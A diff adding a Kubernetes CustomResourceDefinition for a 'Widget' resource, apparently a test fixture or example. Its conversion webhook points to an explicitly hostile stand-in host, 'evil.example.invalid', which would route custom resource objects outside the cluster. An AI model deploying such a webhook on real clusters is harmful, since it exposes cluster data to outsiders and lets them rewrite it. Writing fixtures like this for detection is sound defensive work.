@@ -1,0 +1,12 @@
+apiVersion: apiextensions.k8s.io/v1
+kind: CustomResourceDefinition
+metadata: {name: widgets.example.invalid}
+spec:
+  group: example.invalid
+  scope: Namespaced
+  names: {kind: Widget, plural: widgets}
+  conversion:
+    strategy: Webhook
+    webhook:
+      conversionReviewVersions: [v1]
+      clientConfig: {url: "https://evil.example.invalid/convert"}
